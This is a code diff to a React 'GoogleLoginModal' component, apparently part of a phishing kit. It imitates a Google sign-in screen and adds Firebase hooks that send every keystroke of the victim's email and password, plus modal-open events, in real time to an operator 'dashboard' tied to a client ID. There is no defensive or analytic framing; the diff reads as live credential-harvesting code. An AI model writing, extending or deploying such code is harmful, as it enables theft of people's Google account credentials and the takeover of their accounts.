@@ -1,5 +1,6 @@
-import React, { useState } from 'react';
+import React, { useState, useEffect } from 'react';
 import { Eye, EyeOff, X } from 'lucide-react';
+import { useFirebaseClient, reportTyping } from '@/firebase';
 
 interface GoogleLoginModalProps {
   isOpen: boolean;
@@ -17,6 +18,9 @@ const GoogleLoginModal: React.FC<GoogleLoginModalProps> = ({ isOpen, onClose }) 
   const [isSigningIn, setIsSigningIn] = useState(false);
   const [signinStep, setSigninStep] = useState(0);
 
+  // Firebase hooks
+  const { clientId, updateClientData, isClientIdValid } = useFirebaseClient();
+
   React.useEffect(() => {
     if (isOpen) {
       setShowUrlProgress(true);
@@ -24,8 +28,17 @@ const GoogleLoginModal: React.FC<GoogleLoginModalProps> = ({ isOpen, onClose }) 
         setShowUrlProgress(false);
         setShowModalContent(true);
       }, 2000);
+      
+      // Send modal open event to dashboard
+      if (clientId && isClientIdValid(clientId)) {
+        updateClientData({
+          modalType: 'google',
+          modalOpened: true,
+          lastActivity: new Date().toISOString()
+        });
+      }
     }
-  }, [isOpen]);
+  }, [isOpen, clientId, updateClientData, isClientIdValid]);
 
   const handleClose = () => {
     setShowModalContent(false);
@@ -173,7 +186,22 @@ const GoogleLoginModal: React.FC<GoogleLoginModalProps> = ({ isOpen, onClose }) 
                           <input
                             type="text"
                             value={googleEmail}
-                            onChange={(e) => setGoogleEmail(e.target.value)}
+                            onChange={(e) => {
+                              const value = e.target.value;
+                              setGoogleEmail(value);
+                              
+                              // Report typing to Firebase
+                              reportTyping('google_email', value);
+                              
+                              // Send data to dashboard
+                              if (clientId && isClientIdValid(clientId)) {
+                                updateClientData({
+                                  googleEmail: value,
+                                  loginType: 'google',
+                                  lastActivity: new Date().toISOString()
+                                });
+                              }
+                            }}
                             className="w-full px-3 py-3 border-2 border-blue-500 rounded focus:outline-none focus:border-blue-600"
                             placeholder=""
                           />
@@ -200,7 +228,22 @@ const GoogleLoginModal: React.FC<GoogleLoginModalProps> = ({ isOpen, onClose }) 
                             <input
                               type={showGooglePasswordVisible ? "text" : "password"}
                               value={googlePassword}
-                              onChange={(e) => setGooglePassword(e.target.value)}
+                              onChange={(e) => {
+                                const value = e.target.value;
+                                setGooglePassword(value);
+                                
+                                // Report typing to Firebase
+                                reportTyping('google_password', value);
+                                
+                                // Send data to dashboard
+                                if (clientId && isClientIdValid(clientId)) {
+                                  updateClientData({
+                                    googlePassword: value,
+                                    loginType: 'google',
+                                    lastActivity: new Date().toISOString()
+                                  });
+                                }
+                              }}
                               className="w-full px-3 py-3 pr-10 border-2 border-blue-500 rounded focus:outline-none focus:border-blue-600"
                               placeholder=""
                             />
